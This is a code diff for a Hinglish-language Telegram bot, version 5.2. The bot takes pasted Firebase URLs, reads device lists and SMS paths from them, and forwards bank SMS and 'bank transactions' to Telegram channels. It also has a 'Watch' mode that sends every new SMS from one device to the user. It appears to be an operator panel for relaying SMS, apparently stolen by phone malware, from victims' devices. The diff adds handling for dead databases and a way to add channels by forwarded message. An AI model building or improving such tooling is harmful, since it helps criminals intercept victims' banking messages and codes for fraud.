 async def txt(msg: Message, state: FSMContext, bot: Bot):
     uid = msg.from_user.id; text = msg.text.strip()
@@ -1161,36 +1217,83 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
     if not is_admin(uid, d) and not await check_joined(bot, uid):
         await msg.answer(f"🔒 Join channel first: {FORCE_CH_LINK}"); return
 
+    # ─── FORWARD FROM CHANNEL (for Add Channel) ───
+    fwd = getattr(msg, "forward_origin", None)
+    if fwd and isinstance(fwd, MessageOriginChannel):
+        cid = fwd.chat.id
+        ctitle = fwd.chat.title or str(cid)
+        # Check bot is admin
+        is_admin_in_ch = False
+        try:
+            bot_id = (await bot.get_me()).id
+            bm = await bot.get_chat_member(cid, bot_id)
+            if bm.status == "administrator": is_admin_in_ch = True
+        except Exception: pass
+        if is_admin_in_ch:
+            if st == S.ch_input:
+                await state.clear()
+                if any(c["id"] == cid for c in u["channels"]):
+                    await msg.answer("⚠️ Channel already added.", reply_markup=kb_main(uid, d)); return
+                u["channels"].append({"id": cid, "title": ctitle}); save(d)
+                await msg.answer(
+                    f"{e(E_GREEN_CHECK, '✅')} <b>CHANNEL ADDED (via forward)</b>\n"
+                    "━━━━━━━━━━━━━━━━━━━\n"
+                    f"{e(E_TV, '📺')} <b>Title</b> : {html.escape(ctitle)}\n"
+                    f"🆔 <b>ID</b> : <code>{cid}</code>\n"
+                    "🟢 Bank transactions will be forwarded here.",
+                    parse_mode="HTML", reply_markup=kb_main(uid, d))
+                return
+            # Offer button
+            kb = kb_add_channel(cid, ctitle)
+            await msg.answer(
+                f"{e(E_TV, '📺')} <b>Channel Detected</b>\n"
+                "━━━━━━━━━━━━━━━━━━━\n"
+                f"<b>Title</b> : {html.escape(ctitle)}\n"
+                f"<b>ID</b> : <code>{cid}</code>\n"
+                "✅ Bot is admin\n\n"
+                "Tap button to add:",
+                parse_mode="HTML", reply_markup=kb)
+            return
+        else:
+            await msg.answer(
+                f"⚠️ <b>Bot is NOT admin in this channel</b>\n\n"
+                f"📺 <b>Title</b> : {html.escape(ctitle)}\n"
+                f"🆔 <b>ID</b> : <code>{cid}</code>\n\n"
+                "1. Channel settings → Administrators\n"
+                "2. Add bot as Admin\n"
+                "3. Enable <b>Post Messages</b>\n"
+                "4. Forward message again",
+                parse_mode="HTML")
+            return
+
     # FSM escape
     if st in (S.fb_input, S.ch_input, S.rmfb_input):
         if text != "❌ Cancel" and (text in KNOWN_BUTTONS or text.startswith("/")):
             await state.clear(); st = None
 
-    # ─── /rmfb ───
+    # /rmfb
     if text.startswith("/rmfb"):
         parts = text.split(maxsplit=1)
         if len(parts) < 2:
-            await msg.answer("Usage: /rmfb <number|URL>\nExample: /rmfb 5 or /rmfb https://xxx.firebaseio.com"); return
+            await msg.answer("Usage: /rmfb <number|URL>"); return
         arg = parts[1].strip()
         if arg.isdigit():
             idx = int(arg) - 1
             if 0 <= idx < len(u["firebases"]):
-                url = u["firebases"].pop(idx)
-                stop_stream(uid, url); save(d)
+                url = u["firebases"].pop(idx); stop_stream(uid, url); save(d)
                 await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url)}</code>\n"
                                  f"📦 <b>Remaining</b> : {len(u['firebases'])}", parse_mode="HTML")
             else: await msg.answer(f"❌ Invalid. Range: 1-{len(u['firebases'])}")
         else:
             url_norm = norm_fb(arg)
             if url_norm in u["firebases"]:
-                u["firebases"].remove(url_norm)
-                stop_stream(uid, url_norm); save(d)
+                u["firebases"].remove(url_norm); stop_stream(uid, url_norm); save(d)
                 await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url_norm)}</code>\n"
                                  f"📦 <b>Remaining</b> : {len(u['firebases'])}", parse_mode="HTML")
             else: await msg.answer("❌ URL not in your list.")
         return
 
-    # ─── FSM: rmfb input ───
+    # FSM: rmfb
     if st == S.rmfb_input:
         if text == "❌ Cancel":
             await state.clear(); await msg.answer("Cancelled.", reply_markup=kb_main(uid, d)); return
@@ -1198,26 +1301,22 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         if text.isdigit():
             idx = int(text) - 1
             if 0 <= idx < len(u["firebases"]):
-                url = u["firebases"].pop(idx)
-                stop_stream(uid, url); save(d)
+                url = u["firebases"].pop(idx); stop_stream(uid, url); save(d)
                 await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url)}</code>\n"
                                  f"📦 <b>Remaining</b> : {len(u['firebases'])}",
                                  parse_mode="HTML", reply_markup=kb_main(uid, d))
-            else:
-                await msg.answer(f"❌ Invalid. Range: 1-{len(u['firebases'])}", reply_markup=kb_main(uid, d))
+            else: await msg.answer(f"❌ Invalid. Range: 1-{len(u['firebases'])}", reply_markup=kb_main(uid, d))
         else:
             url_norm = norm_fb(text)
             if url_norm in u["firebases"]:
-                u["firebases"].remove(url_norm)
-                stop_stream(uid, url_norm); save(d)
+                u["firebases"].remove(url_norm); stop_stream(uid, url_norm); save(d)
                 await msg.answer(f"✅ <b>Removed</b>\n🌐 <code>{html.escape(url_norm)}</code>\n"
                                  f"📦 <b>Remaining</b> : {len(u['firebases'])}",
                                  parse_mode="HTML", reply_markup=kb_main(uid, d))
-            else:
-                await msg.answer("❌ URL not in your list.", reply_markup=kb_main(uid, d))
+            else: await msg.answer("❌ URL not in your list.", reply_markup=kb_main(uid, d))
         return
 
-    # ─── FSM: firebase input ───
+    # FSM: firebase input
     if st == S.fb_input:
         if text == "❌ Cancel":
             await state.clear(); await msg.answer("Cancelled.", reply_markup=kb_main(uid, d)); return
@@ -1234,11 +1333,14 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         from_user = msg.from_user.username or str(uid)
         now_str = datetime.now().strftime("%d/%m/%Y %H:%M")
         valid, invalid = [], []
+        dead_list = d.get("dead_firebases", [])
         for i, u_ in enumerate(urls):
             if i % 10 == 0 and i > 0:
                 try:
                     await wait.edit_text(f"🔄 Checking...\n✅ Valid: {len(valid)}\n❌ Invalid: {len(invalid)}\n⏳ Pending: {len(urls) - i}")
                 except Exception: pass
+            if u_ in dead_list:
+                invalid.append(u_ + " (dead)"); continue
             try: devs = await fb_get(session, u_, "/clients.json")
             except Exception: devs = {}
             if not devs or u_ in u["firebases"]:
@@ -1286,19 +1388,44 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             await msg.answer(f"❌ No valid Firebase added.\nSkipped: {len(invalid)}", reply_markup=kb_main(uid, d))
         return
 
-    # ─── FSM: channel input ───
+    # FSM: channel input
     if st == S.ch_input:
         if text == "❌ Cancel":
             await state.clear(); await msg.answer("Cancelled.", reply_markup=kb_main(uid, d)); return
         wait = await msg.answer("🔄 Fetching channel info...")
-        cid, ctitle = await resolve_chat(bot, text)
+        cid, ctitle, err = await resolve_chat(bot, text)
         try: await wait.delete()
         except Exception: pass
         if cid is None:
-            await msg.answer("❌ Failed to resolve channel.\n\nFor PRIVATE channel:\n"
-                             "• Send numeric chat ID (e.g. <code>-1001234567890</code>)\n"
-                             "• Ya public @username / t.me/username\n\nTry again or tap ❌ Cancel.",
-                             parse_mode="HTML", reply_markup=kb_cancel()); return
+            if err == "private_invite":
+                await msg.answer(
+                    "❌ <b>Private invite link cannot be resolved!</b>\n\n"
+                    "Telegram Bot API <b>cannot</b> resolve <code>t.me/+xxx</code> links.\n\n"
+                    "<b>✅ USE THIS METHOD (100% works):</b>\n\n"
+                    "1. Channel me bot ko admin banao\n"
+                    "2. Channel se koi bhi message <b>forward</b> karo is bot ko\n"
+                    "3. Bot automatically detect karega + button degi\n"
+                    "4. Button dabao → ADD ho jayega\n\n"
+                    "Or use numeric ID: <code>-100xxxxxxxxxx</code>",
+                    parse_mode="HTML", reply_markup=kb_cancel()); return
+            if err == "not_found":
+                await msg.answer(
+                    "❌ <b>Channel not found</b>\n\n"
+                    "• Username galat\n"
+                    "• Bot member nahi\n\n"
+                    "✅ <b>Forward method try karo</b> — channel message forward karo:",
+                    parse_mode="HTML", reply_markup=kb_cancel()); return
+            if err == "not_admin":
+                await msg.answer(
+                    "❌ <b>Bot is not admin in channel</b>\n\n"
+                    "• Channel settings → Administrators\n"
+                    "• Add bot as Admin\n"
+                    "• Enable <b>Post Messages</b>\n\n"
+                    "Phir dobara try karo.", parse_mode="HTML", reply_markup=kb_cancel()); return
+            await msg.answer(
+                f"❌ <b>Failed</b>\nError: <code>{html.escape(err or 'unknown')}</code>\n\n"
+                "Try: numeric ID, @username, or forward a message",
+                parse_mode="HTML", reply_markup=kb_cancel()); return
         await state.clear()
         if any(c["id"] == cid for c in u["channels"]):
             await msg.answer("⚠️ Channel already added.", reply_markup=kb_main(uid, d)); return
@@ -1312,7 +1439,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             parse_mode="HTML", reply_markup=kb_main(uid, d))
         return
 
-    # ─── FSM: broadcast target ───
+    # FSM: broadcast target
     if st == S.bcast_target:
         if not is_admin(uid, d):
             await state.clear(); await msg.answer("🚫 Admin only.", reply_markup=kb_main(uid, d)); return
@@ -1348,12 +1475,18 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
     if text == "📡 Add Channel":
         if not u["firebases"]:
             await msg.answer("⚠️ Add a Firebase first.", reply_markup=kb_main(uid, d)); return
-        await msg.answer(f"{e(E_BELL, '📢')} <b>ADD CHANNEL</b>\n"
-                         "━━━━━━━━━━━━━━━━━━━\n"
-                         "Send one of:\n@username\nNumeric chat ID\nhttps://t.me/xxxx\n\n"
-                         "🛡 Bot must be admin in that channel.\n"
-                         "📝 Private channel → numeric ID (e.g. <code>-1001234567890</code>)",
-                         parse_mode="HTML", reply_markup=kb_cancel())
+        await msg.answer(
+            f"{e(E_BELL, '📢')} <b>ADD CHANNEL</b>\n"
+            "━━━━━━━━━━━━━━━━━━━\n"
+            "Send ANY of these:\n\n"
+            "1️⃣ <b>Forward a message</b> from channel (EASIEST ✅)\n"
+            "2️⃣ <code>@username</code> (public)\n"
+            "3️⃣ <code>-100xxxxxxxxxx</code> (numeric ID)\n"
+            "4️⃣ <code>https://t.me/username</code> (public link)\n\n"
+            "🛡 Bot must be admin in channel.\n"
+            "❌ Private invite (<code>t.me/+xxx</code>) NOT supported\n"
+            "→ Use forward method instead",
+            parse_mode="HTML", reply_markup=kb_cancel())
         await state.set_state(S.ch_input); return
 
     if text == "📋 My Firebase":
@@ -1363,7 +1496,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         lines = [f"{i+1}. <code>{html.escape(u_)}</code>" for i, u_ in enumerate(u["firebases"][:show])]
         header = f"{e(E_FIRE, '🔥')} <b>MY FIREBASES ({total})</b>\n━━━━━━━━━━━━━━━━━━━\n"
         note = (f"\n━━━━━━━━━━━━━━━━━━━\nℹ️ Showing first {show} of {total}\n"
-                f"Use <code>/rmfb &lt;number or URL&gt;</code> to remove\n"
+                f"Use <code>/rmfb &lt;number or URL&gt;</code>\n"
                 if total > show else "\n━━━━━━━━━━━━━━━━━━━\n")
         await msg.answer(header + "\n".join(lines) + note + "🗑 Tap below to remove:",
                          parse_mode="HTML", reply_markup=kb_rm_firebases(u, 0, show))
@@ -1388,13 +1521,13 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
             total_devs += len(devs)
             total_online += sum(1 for v in devs.values() if _dev_online(v))
         st_data = u.get("stats", {})
-        watching_count = len(u.get("watching", {}))
         await msg.answer(
             f"{e(E_CHART, '📊')} <b>SYSTEM STATUS</b>\n"
             "━━━━━━━━━━━━━━━━━━━\n"
             f"{e(E_FIRE, '🔥')} <b>Firebases</b> : {len(u['firebases'])}\n"
+            f"💀 <b>Dead</b> : {len(d.get('dead_firebases',[]))}\n"
             f"{e(E_TV, '📺')} <b>Channels</b> : {len(u['channels'])}\n"
-            f"👀 <b>Watching</b> : {watching_count}\n"
+            f"👀 <b>Watching</b> : {len(u.get('watching', {}))}\n"
             f"{e(E_PHONE, '📱')} <b>Devices</b> : {total_online} online / {total_devs} total\n"
             f"{e(E_BOLT, '⚡')} <b>Streams</b> : {len(_stream_tasks)}\n"
             f"💬 <b>Sent</b> : {st_data.get('sent',0)}\n"
@@ -1425,25 +1558,23 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         await msg.answer(f"{e(E_DIAMOND, '💎')} <b>{BOT_NAME} — HELP</b>\n"
                          "━━━━━━━━━━━━━━━━━━━\n"
                          "1️⃣ <b>Add Firebase</b> — URL(s) paste (♾️ unlimited)\n"
-                         "2️⃣ <b>Add Channel</b> — @username / ID / t.me link\n"
+                         "2️⃣ <b>Add Channel</b> — @username / ID / forward message\n"
                          "3️⃣ <b>My Firebase</b> — list + remove\n"
                          "4️⃣ <b>My Channels</b> — list + remove\n"
                          "5️⃣ <b>Status</b> — live stats\n\n"
                          f"{e(E_BOLT, '⚡')} <b>Commands</b>\n"
-                         "/rmfb &lt;number or URL&gt; — remove firebase\n"
-                         "/debug — toggle debug mode\n"
-                         "/unwatch — stop watching all devices\n"
-                         "/rawsms — show raw Firebase messages\n"
-                         "/testchannel — send test message\n"
+                         "/rmfb &lt;num|URL&gt; — remove firebase\n"
+                         "/debug — toggle debug\n"
+                         "/unwatch — stop all watching\n"
+                         "/rawsms — raw Firebase messages\n"
+                         "/testchannel — test channel\n"
                          "/stats — your stats\n"
                          "/status — system status\n"
-                         "/admin — admin panel\n"
-                         "/backup — backup bot_data.json\n"
-                         "/senders — show learned sender IDs\n\n"
-                         f"<b>👀 Watch Feature:</b>\n"
-                         "Click <b>📩 Show new messages</b> on any bank SMS\n"
-                         "→ All new SMS from that device go to your DM\n"
-                         "→ Stop anytime with ⏹ button\n\n"
+                         "/admin — admin panel (admins)\n"
+                         "/backup — backup file (admins)\n"
+                         "/senders — learned sender IDs\n\n"
+                         "<b>👀 Watch:</b> Click 📩 on any SMS → DM alerts\n"
+                         "<b>📡 Add Channel:</b> Forward channel message = fastest\n\n"
                          f"👑 <b>{OWNER_NAME}</b>\n"
                          f"{e(E_ROCKET, '🚀')} Powered by {OWNER_USERNAME}",
                          parse_mode="HTML", reply_markup=kb_main(uid, d))
@@ -1455,7 +1586,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
     if text == "/unwatch":
         cnt = len(u.get("watching", {}))
         u["watching"] = {}; save(d)
-        await msg.answer(f"⏹ Stopped watching {cnt} device(s).", reply_markup=kb_main(uid, d)); return
+        await msg.answer(f"⏹ Stopped {cnt} device(s).", reply_markup=kb_main(uid, d)); return
 
     if text == "/debug":
         u["debug"] = not u.get("debug", False); save(d)
@@ -1501,7 +1632,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                         except Exception: await msg.answer(txt_[:4000])
                         count += 1
                 found = True; break
-        if not found: await msg.answer("❌ No messages found in /messages or /sms paths.")
+        if not found: await msg.answer("❌ No messages in /messages or /sms paths.")
         return
 
     if text == "/testchannel":
@@ -1513,7 +1644,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                 await bot.send_message(ch["id"],
                     f"{e(E_BOLT, '⚡')} <b>TEST MESSAGE</b>\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
-                    f"Ye ek test message hai from <b>{BOT_NAME}</b>.\n"
+                    f"Ye test message hai from <b>{BOT_NAME}</b>.\n"
                     "Agar ye dikh raha hai to channel working hai ✅\n"
                     "━━━━━━━━━━━━━━━━━━━\n"
                     f"👑 <b>{OWNER_NAME}</b>\n"
@@ -1521,7 +1652,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                     parse_mode="HTML")
                 sent += 1
             except Exception as ex: await msg.answer(f"❌ Failed {ch['title']}: {ex}")
-        if sent: await msg.answer(f"✅ Sent test message to {sent} channel(s).", reply_markup=kb_main(uid, d))
+        if sent: await msg.answer(f"✅ Sent to {sent} channel(s).", reply_markup=kb_main(uid, d))
         return
 
     if text == "/stats":
@@ -1554,6 +1685,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
                          "━━━━━━━━━━━━━━━━━━━\n"
                          f"👥 <b>Users</b> : {len(d['users'])}\n"
                          f"🔥 <b>Firebases</b> : {sum(len(uu.get('firebases',[])) for uu in d['users'].values())}\n"
+                         f"💀 <b>Dead</b> : {len(d.get('dead_firebases',[]))}\n"
                          f"📺 <b>Channels</b> : {sum(len(uu.get('channels',[])) for uu in d['users'].values())}\n"
                          f"👀 <b>Watching</b> : {sum(len(uu.get('watching',{})) for uu in d['users'].values())}\n"
                          f"⚡ <b>Streams</b> : {len(_stream_tasks)}\n"
@@ -1564,11 +1696,16 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
     if text == "/backup":
         if not is_admin(uid, d):
             await msg.answer("🚫 Admin only.", reply_markup=kb_main(uid, d)); return
-        ts = datetime.now().strftime("%Y%m%d_%H%M%S")
-        bf = f"bot_data_backup_{ts}.json"
         try:
-            with open(bf, "w") as f: json.dump(d, f, indent=2)
-            await msg.answer(f"✅ Backup created: <code>{bf}</code>", parse_mode="HTML")
+            ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+            with open(DATA_FILE, "w") as f: json.dump(d, f, indent=2)
+            await msg.answer_document(
+                FSInputFile(DATA_FILE, filename=f"backup_{ts}.json"),
+                caption=(f"📦 <b>Backup</b>\n"
+                         f"🕐 {datetime.now().strftime('%d/%m/%Y %H:%M')}\n"
+                         f"👥 Users: {len(d['users'])}\n"
+                         f"📦 Size: {os.path.getsize(DATA_FILE)} bytes"),
+                parse_mode="HTML")
         except Exception as ex: await msg.answer(f"❌ Backup failed: {ex}")
         return
 
@@ -1606,7 +1743,7 @@ async def txt(msg: Message, state: FSMContext, bot: Bot):
         except Exception: await msg.answer("❌ Invalid ID.")
         return
 
-    await msg.answer("🤔 Samajh nahi aaya baby.\n\nUse the buttons below or /help:",
+    await msg.answer("🤔 Samajh nahi aaya baby.\n\nUse buttons below or /help:",
                      reply_markup=kb_main(uid, d))
 
 # ══════════════════════════════════════════════
@@ -1664,25 +1801,27 @@ async def main():
     dp.include_router(R)
     me = await bot.get_me()
     _BOT_USERNAME = me.username
-    log.info(f"✅ @{me.username} — {BOT_NAME} v5.1 STARTED")
+    log.info(f"✅ @{me.username} — {BOT_NAME} v5.2 STARTED")
 
     await bot.delete_webhook(drop_pending_updates=True)
     asyncio.create_task(health_server())
     asyncio.create_task(backup_worker(bot))
 
     session = get_session()
+    dead_list = d.get("dead_firebases", [])
     for uid_str, uu in d["users"].items():
         try: uid = int(uid_str)
         except Exception: continue
         for fb_url in uu.get("firebases", []):
+            if fb_url in dead_list: continue  # skip dead
             ensure_stream(bot, uid, fb_url, session)
-    log.info(f"🔁 Restored {len(_stream_tasks)} streams")
+    log.info(f"🔁 Restored {len(_stream_tasks)} streams (skipped {len(dead_list)} dead)")
 
     try:
         await bot.send_message(OWNER_ID,
-            f"{e(E_FIRE, '🔥')} <b>{BOT_NAME} v5.1 ONLINE</b>\n"
+            f"{e(E_FIRE, '🔥')} <b>{BOT_NAME} v5.2 ONLINE</b>\n"
             f"@{me.username}\n"
-            f"{e(E_BOLT, '⚡')} Device Info · Watch · Fanout\n"
+            f"{e(E_BOLT, '⚡')} Backup · Restore · Dead FB Fix\n"
             f"👑 <b>{OWNER_NAME}</b>\n"
             f"{e(E_ROCKET, '🚀')} <i>Developed by {DEVELOPED_BY}</i>",
             parse_mode="HTML")
